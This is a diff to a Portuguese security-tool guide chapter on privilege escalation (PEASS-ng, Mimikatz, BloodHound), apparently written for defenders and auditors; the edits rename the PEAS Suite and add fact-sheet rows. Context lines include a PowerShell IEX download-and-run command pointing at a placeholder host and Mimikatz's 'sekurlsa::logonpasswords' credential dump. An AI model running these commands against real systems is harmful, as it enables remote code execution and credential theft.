@@ -7,15 +7,19 @@ revisado: 2026-11-30
 
 Reúne ferramentas que mostram como permissões, configurações e credenciais podem levar a privilégios altos. Equipes de defesa e auditoria as usam para encontrar o que corrigir. PEASS-ng revisa uma máquina Linux ou Windows, Mimikatz demonstra o risco de credenciais na memória e BloodHound mostra as relações do *Active Directory*.
 
+<!-- gerado: tabela -->
+
 | Ferramenta | Para que serve | Destaca-se em | Interface | Licença | No Kali |
 | --- | --- | --- | --- | --- | --- |
-| [PEAS Suite](#61-peas-suite-linpeas-winpeas) | Listar configurações inseguras que permitem elevar privilégios em Linux e Windows. | Enumerar vetores de escalonamento de privilégios; escopo: sistema operacional local (Linux e Windows) | Terminal | Livre (GPL-2.0 ou posterior, com ressalvas do projeto) | Já vem instalada |
+| [PEASS-ng](#61-peas-suite-linpeas-winpeas) | Listar configurações inseguras que permitem elevar privilégios em Linux e Windows. | Enumerar vetores de escalonamento de privilégios; escopo: sistema operacional local (Linux e Windows) | Terminal | Livre (GPL-2.0 ou posterior, com ressalvas do projeto) | Já vem instalada |
 | [Mimikatz](#62-mimikatz) | Demonstrar como credenciais ficam expostas na memória de sistemas Windows. | Demonstrar o risco de credenciais em cache; escopo: memória do LSASS no Windows | Terminal | Livre (CC BY 4.0) | Já vem instalada |
 | [BloodHound](#63-bloodhound) | Visualizar em grafos permissões e relações de risco no *Active Directory*. | Encontrar caminhos de ataque até grupos privilegiados; escopo: grafo de relações do *Active Directory* | Web | Livre (Apache-2.0) | [Instalação avulsa](#63-bloodhound) |
 
+<!-- /gerado -->
+
 **Também úteis nesta categoria:** [NetExec](05-exploracao-servicos-bancos-dados.md#54-netexec-nxc), para avaliar credenciais e permissões em redes Windows e *Active Directory*.
 
-## 6.1 PEAS Suite (LinPEAS / WinPEAS) <span class="tool-version">build 2026-11-30</span> { #61-peas-suite-linpeas-winpeas data-toc-label="6.1 PEAS Suite (LinPEAS / WinPEAS)" }
+## 6.1 PEASS-ng (LinPEAS / WinPEAS) <span class="tool-version">build 2026-11-30</span> { #61-peas-suite-linpeas-winpeas data-toc-label="6.1 PEASS-ng" }
 
 <span class="tool-tag">vulnerabilidades</span> <span class="tool-tag">windows</span> <span class="tool-tag">terminal</span>
 
@@ -23,6 +27,7 @@ Reúne ferramentas que mostram como permissões, configurações e credenciais p
 
 | Ficha rápida | |
 | --- | --- |
+| Destaca-se em | Enumerar vetores de escalonamento de privilégios; escopo: sistema operacional local (Linux e Windows) |
 | Interface | Terminal |
 | Licença | Livre (GPL-2.0 ou posterior, com ressalvas do projeto) |
 | Sistemas | Linux, outros Unix, macOS e Windows |
@@ -32,7 +37,7 @@ Reúne ferramentas que mostram como permissões, configurações e credenciais p
 
 ??? info "Como funciona"
 
-    A PEAS Suite (*Privilege Escalation Awesome Scripts*) reúne duas ferramentas de enumeração — LinPEAS (*shell script*, para sistemas Unix-like) e WinPEAS (C#/.NET, com versões em PowerShell e em lote, para Windows) — que procuram, no sistema em que são executadas, configurações que permitem escalonar privilégios.
+    O PEASS-ng (*Privilege Escalation Awesome Scripts Suite*) reúne duas ferramentas de enumeração — LinPEAS (*shell script*, para sistemas Unix-like) e WinPEAS (C#/.NET, com versões em PowerShell e em lote, para Windows) — que procuram, no sistema em que são executadas, configurações que permitem escalonar privilégios.
 
     Em baixo nível, os *scripts* não exploram vulnerabilidades diretamente; em vez disso, executam centenas de verificações determinísticas e heurísticas (leitura de permissões de arquivos SUID/SGID, análise de tarefas *cron*/*Scheduled Tasks*, enumeração de capacidades do *kernel*, busca por credenciais em arquivos de configuração e histórico de *shell*, verificação de *binários* com permissões de execução elevadas) e correlacionam os achados com bancos de dados conhecidos de técnicas de escalonamento (como o GTFOBins), destacando os resultados por cores (vermelho sobre amarelo para os achados mais prováveis e vermelho para configurações suspeitas).
 
@@ -90,6 +95,7 @@ powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://<seu_ip>:808
 
 | Ficha rápida | |
 | --- | --- |
+| Destaca-se em | Demonstrar o risco de credenciais em cache; escopo: memória do LSASS no Windows |
 | Interface | Terminal |
 | Licença | Livre (CC BY 4.0) |
 | Sistemas | Windows |
@@ -151,7 +157,7 @@ sekurlsa::logonpasswords
 
 **O que observar:** As sessões abertas e os dados guardados de cada conta; com proteções ativas, como o *Credential Guard*, parte deles deixa de aparecer.
 
-**Veja também:** [PEAS Suite](#61-peas-suite-linpeas-winpeas) (alternativa: procura credenciais expostas em arquivos) · [Hashcat](08-criptoanalise-senhas.md#81-hashcat) (complemento: avalia a força dos *hashes*) · [BloodHound](#63-bloodhound) (complemento: mostra relações de risco no domínio)
+**Veja também:** [PEASS-ng](#61-peas-suite-linpeas-winpeas) (alternativa: procura credenciais expostas em arquivos) · [Hashcat](08-criptoanalise-senhas.md#81-hashcat) (complemento: avalia a força dos *hashes*) · [BloodHound](#63-bloodhound) (complemento: mostra relações de risco no domínio)
 
 ## 6.3 BloodHound <span class="tool-version">v9.10.1</span> { #63-bloodhound data-toc-label="6.3 BloodHound" }
 
@@ -161,6 +167,7 @@ sekurlsa::logonpasswords
 
 | Ficha rápida | |
 | --- | --- |
+| Destaca-se em | Encontrar caminhos de ataque até grupos privilegiados; escopo: grafo de relações do *Active Directory* |
 | Interface | Web |
 | Licença | Livre (Apache-2.0) |
 | Sistemas | Linux, Windows e macOS (com Docker) |
